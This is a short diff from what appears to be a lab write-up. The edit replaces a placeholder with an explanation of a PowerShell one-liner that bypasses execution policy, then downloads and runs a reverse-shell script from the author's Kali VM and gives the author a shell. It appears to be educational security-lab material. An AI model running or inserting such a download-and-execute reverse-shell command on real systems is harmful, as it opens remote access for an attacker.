@@ -108,7 +108,7 @@ The command used without the URL syntax is the following:
 
 powershell.exe -exec Bypass -noexit -C "IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.50/revshell.ps1')"
 
-This command ------------------------------------------.
+This command runs powershell bypassing the execution policy and marks to not exit powershell after running. Next, it invokes a web request to download the string specified, which is from my Kali VM.
 
 Running the URL gave me a shell on my Kali VM!
 
